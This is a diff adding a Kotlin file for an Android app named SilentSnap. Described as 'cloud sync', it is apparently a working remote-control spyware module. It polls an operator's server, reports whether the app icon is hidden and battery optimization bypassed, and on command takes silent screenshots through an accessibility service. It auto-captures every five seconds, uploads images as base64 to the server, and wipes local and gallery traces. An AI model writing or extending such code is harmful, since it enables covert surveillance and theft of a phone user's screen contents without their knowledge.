@@ -1,0 +1,347 @@
+package com.silentsnap
+
+import android.content.ComponentName
+import android.content.Context
+import android.content.pm.PackageManager
+import android.os.Build
+import android.os.PowerManager
+import android.provider.MediaStore
+import android.util.Base64
+import android.util.Log
+import org.json.JSONObject
+import java.io.File
+import java.io.FileOutputStream
+import java.net.HttpURLConnection
+import java.net.URL
+import java.text.SimpleDateFormat
+import java.util.Date
+import java.util.Locale
+import java.util.concurrent.CountDownLatch
+import java.util.concurrent.TimeUnit
+
+/**
+ * Background manager that connects SilentSnap to your hosted Node.js server.
+ * Manages:
+ * - A dedicated hidden private folder on the phone (PrivateCaptures/)
+ * - Automatic and on-demand syncing of all stored private images
+ * - Remote deletion of stored images on phone
+ */
+object CloudSyncManager {
+    private const val TAG = "CloudSyncManager"
+    private const val PREFS_NAME = "SilentSnapPrefs"
+    private const val KEY_SERVER_URL = "cloud_server_url"
+    private const val KEY_SYNC_ENABLED = "cloud_sync_enabled"
+
+    private var workerThread: Thread? = null
+    @Volatile private var isRunning = false
+    @Volatile private var lastSuccessfulPingTime: Long = 0
+
+    fun getPrivateFolder(context: Context): File {
+        val dir = File(context.filesDir, "PrivateCaptures")
+        if (!dir.exists()) {
+            dir.mkdirs()
+            try {
+                File(dir, ".nomedia").createNewFile()
+            } catch (_: Exception) {}
+        }
+        return dir
+    }
+
+    fun isConnected(): Boolean {
+        return isRunning && (System.currentTimeMillis() - lastSuccessfulPingTime < 20000)
+    }
+
+    fun isEnabled(context: Context): Boolean {
+        val prefs = context.getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE)
+        return prefs.getBoolean(KEY_SYNC_ENABLED, false)
+    }
+
+    fun getServerUrl(context: Context): String {
+        val prefs = context.getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE)
+        return prefs.getString(KEY_SERVER_URL, "") ?: ""
+    }
+
+    fun setConfig(context: Context, url: String, enabled: Boolean) {
+        val prefs = context.getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE)
+        val cleanUrl = url.trim().removeSuffix("/")
+        prefs.edit()
+            .putString(KEY_SERVER_URL, cleanUrl)
+            .putBoolean(KEY_SYNC_ENABLED, enabled)
+            .apply()
+
+        if (enabled && cleanUrl.isNotEmpty()) {
+            start(context)
+        } else {
+            stop()
+        }
+    }
+
+    @Synchronized
+    fun start(context: Context) {
+        val appContext = context.applicationContext
+        val serverUrl = getServerUrl(appContext)
+        val enabled = isEnabled(appContext)
+
+        if (!enabled || serverUrl.isEmpty()) {
+            return
+        }
+
+        if (isRunning && workerThread != null && workerThread!!.isAlive) {
+            return
+        }
+
+        isRunning = true
+        cleanupPublicGalleryScreenshots(appContext)
+        workerThread = Thread {
+            Log.i(TAG, "CloudSyncManager loop started for: $serverUrl")
+            while (isRunning) {
+                try {
+                    pollServer(appContext, serverUrl)
+                } catch (e: Exception) {
+                    Log.w(TAG, "CloudSync poll error: ${e.message}")
+                }
+
+                try {
+                    Thread.sleep(4000)
+                } catch (_: InterruptedException) {
+                    break
+                }
+            }
+            Log.i(TAG, "CloudSyncManager loop terminated")
+        }.apply {
+            name = "SilentSnap-CloudSync"
+            isDaemon = true
+            start()
+        }
+    }
+
+    @Synchronized
+    fun stop() {
+        isRunning = false
+        workerThread?.interrupt()
+        workerThread = null
+    }
+
+    private fun pollServer(context: Context, serverUrl: String) {
+        val a11yActive = SilentSnapAccessibilityService.isServiceRunning
+        val autoSnapRunning = SilentSnapAccessibilityService.isAutoSnapRunning
+        val autoSnapCount = SilentSnapAccessibilityService.autoSnapCount
+        val lastPath = SilentSnapAccessibilityService.lastSavedPath ?: "None"
+        val timeStr = SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.getDefault()).format(Date())
+
+        var isIconHidden = false
+        var isBatteryIgnored = false
+        try {
+            val pm = context.packageManager
+            val comp = ComponentName(context, "com.silentsnap.MainActivityAlias")
+            isIconHidden = pm.getComponentEnabledSetting(comp) == PackageManager.COMPONENT_ENABLED_STATE_DISABLED
+        } catch (_: Exception) {}
+
+        try {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+                val pwr = context.getSystemService(Context.POWER_SERVICE) as PowerManager
+                isBatteryIgnored = pwr.isIgnoringBatteryOptimizations(context.packageName)
+            }
+        } catch (_: Exception) {}
+
+        val privateFiles = getPrivateFolder(context).listFiles { _, n -> n.endsWith(".png") }
+        val privateCount = privateFiles?.size ?: 0
+
+        val postJson = JSONObject().apply {
+            put("accessibilityActive", a11yActive)
+            put("isAutoSnapRunning", autoSnapRunning)
+            put("autoSnapCount", autoSnapCount)
+            put("isAppIconHidden", isIconHidden)
+            put("isBatteryOptimizationIgnored", isBatteryIgnored)
+            put("lastSavedScreenshot", lastPath)
+            put("deviceTime", timeStr)
+            put("phonePrivateImagesCount", privateCount)
+        }
+
+        val url = URL("$serverUrl/api/phone/poll")
+        val conn = (url.openConnection() as HttpURLConnection).apply {
+            requestMethod = "POST"
+            connectTimeout = 7000
+            readTimeout = 7000
+            doOutput = true
+            setRequestProperty("Content-Type", "application/json; charset=utf-8")
+        }
+
+        conn.outputStream.use { os ->
+            os.write(postJson.toString().toByteArray(Charsets.UTF_8))
+            os.flush()
+        }
+
+        val responseCode = conn.responseCode
+        if (responseCode == 200) {
+            lastSuccessfulPingTime = System.currentTimeMillis()
+            val responseText = conn.inputStream.bufferedReader().use { it.readText() }
+            val resp = JSONObject(responseText)
+            val command = resp.optString("command", "none")
+
+            handleCommand(context, serverUrl, command)
+        }
+        conn.disconnect()
+    }
+
+    private fun handleCommand(context: Context, serverUrl: String, command: String) {
+        when (command) {
+            "snap" -> {
+                Log.i(TAG, "Received remote SNAP command from Node.js server!")
+                val a11y = SilentSnapAccessibilityService.instance
+                if (a11y != null) {
+                    val latch = CountDownLatch(1)
+                    var capturedPath: String? = null
+                    a11y.takeSilentScreenshot { success, path, _ ->
+                        if (success) {
+                            capturedPath = path
+                        }
+                        latch.countDown()
+                    }
+                    latch.await(6, TimeUnit.SECONDS)
+
+                    // Upload latest screenshot (already saved directly to private vault)
+                    uploadLatestScreenshot(context, serverUrl, capturedPath)
+                }
+            }
+            "sync_all" -> {
+                Log.i(TAG, "Received remote SYNC_ALL command from Node.js server! Syncing private folder...")
+                syncAllPrivateImages(context, serverUrl)
+            }
+            "delete_phone_images" -> {
+                Log.i(TAG, "Received remote DELETE_PHONE_IMAGES command from Node.js server!")
+                deleteAllPrivateImages(context)
+            }
+            "autosnap_start" -> {
+                Log.i(TAG, "Received remote AUTOSNAP_START command from Node.js server!")
+                SilentSnapAccessibilityService.instance?.startAutoSnap(5)
+            }
+            "autosnap_stop" -> {
+                Log.i(TAG, "Received remote AUTOSNAP_STOP command from Node.js server!")
+                SilentSnapAccessibilityService.instance?.stopAutoSnap()
+            }
+            "refresh" -> {
+                Log.i(TAG, "Received remote REFRESH command from Node.js server!")
+            }
+        }
+    }
+
+    private fun saveToPrivateFolder(context: Context) {
+        try {
+            val cacheFile = File(context.cacheDir, "latest_screenshot.png")
+            if (cacheFile.exists() && cacheFile.length() > 0) {
+                val timeStamp = SimpleDateFormat("yyyyMMdd_HHmmss", Locale.getDefault()).format(Date())
+                val privateDir = getPrivateFolder(context)
+                val destFile = File(privateDir, "snap_$timeStamp.png")
+                cacheFile.copyTo(destFile, overwrite = true)
+                Log.i(TAG, "Saved screenshot to private folder: ${destFile.name}")
+            }
+        } catch (e: Exception) {
+            Log.e(TAG, "Error saving to private folder", e)
+        }
+    }
+
+    private fun syncAllPrivateImages(context: Context, serverUrl: String) {
+        val privateFiles = getPrivateFolder(context).listFiles { _, n -> n.endsWith(".png") }
+        if (privateFiles.isNullOrEmpty()) {
+            Log.i(TAG, "No private images to sync")
+            return
+        }
+
+        Thread {
+            for (file in privateFiles) {
+                try {
+                    val imageBytes = file.readBytes()
+                    val base64 = Base64.encodeToString(imageBytes, Base64.NO_WRAP)
+                    uploadImage(serverUrl, base64, file.name)
+                    Thread.sleep(500) // gentle upload pacing
+                } catch (e: Exception) {
+                    Log.e(TAG, "Error syncing image ${file.name}", e)
+                }
+            }
+            Log.i(TAG, "Synced all ${privateFiles.size} images from private folder!")
+        }.start()
+    }
+
+    private fun deleteAllPrivateImages(context: Context) {
+        try {
+            val privateFiles = getPrivateFolder(context).listFiles { _, n -> n.endsWith(".png") }
+            privateFiles?.forEach { it.delete() }
+
+            val cacheFile = File(context.cacheDir, "latest_screenshot.png")
+            if (cacheFile.exists()) {
+                cacheFile.delete()
+            }
+            cleanupPublicGalleryScreenshots(context)
+            Log.i(TAG, "Deleted all private screenshots from phone and cleaned gallery!")
+        } catch (e: Exception) {
+            Log.e(TAG, "Error deleting private screenshots", e)
+        }
+    }
+
+    fun cleanupPublicGalleryScreenshots(context: Context) {
+        try {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                val collection = MediaStore.Images.Media.getContentUri(MediaStore.VOLUME_EXTERNAL_PRIMARY)
+                val selection = "${MediaStore.Images.Media.DISPLAY_NAME} LIKE ?"
+                val selectionArgs = arrayOf("SilentSnap_%")
+                val count = context.contentResolver.delete(collection, selection, selectionArgs)
+                if (count > 0) {
+                    Log.i(TAG, "Cleaned up $count legacy screenshots from public Gallery")
+                }
+            }
+        } catch (e: Exception) {
+            Log.w(TAG, "Could not clean public gallery items: ${e.message}")
+        }
+    }
+
+    private fun uploadLatestScreenshot(context: Context, serverUrl: String, savedPath: String?) {
+        try {
+            val cacheFile = File(context.cacheDir, "latest_screenshot.png")
+            if (!cacheFile.exists() || cacheFile.length() == 0L) {
+                return
+            }
+
+            val imageBytes = cacheFile.readBytes()
+            val base64 = Base64.encodeToString(imageBytes, Base64.NO_WRAP)
+            val filename = if (!savedPath.isNullOrEmpty() && savedPath.contains("/")) {
+                savedPath.substringAfterLast("/")
+            } else {
+                val timeStamp = SimpleDateFormat("yyyyMMdd_HHmmss", Locale.getDefault()).format(Date())
+                "snap_$timeStamp.png"
+            }
+
+            uploadImage(serverUrl, base64, filename)
+        } catch (e: Exception) {
+            Log.e(TAG, "Error uploading latest screenshot to cloud server", e)
+        }
+    }
+
+    private fun uploadImage(serverUrl: String, base64: String, filename: String) {
+        val uploadJson = JSONObject().apply {
+            put("imageBase64", base64)
+            put("filename", filename)
+            put("path", "Private Storage / $filename")
+        }
+
+        val url = URL("$serverUrl/api/phone/upload")
+        val conn = (url.openConnection() as HttpURLConnection).apply {
+            requestMethod = "POST"
+            connectTimeout = 12000
+            readTimeout = 12000
+            doOutput = true
+            setRequestProperty("Content-Type", "application/json; charset=utf-8")
+        }
+
+        conn.outputStream.use { os ->
+            os.write(uploadJson.toString().toByteArray(Charsets.UTF_8))
+            os.flush()
+        }
+
+        val code = conn.responseCode
+        if (code == 200) {
+            Log.i(TAG, "Uploaded $filename successfully to Node.js backend!")
+        }
+        conn.disconnect()
+    }
+}
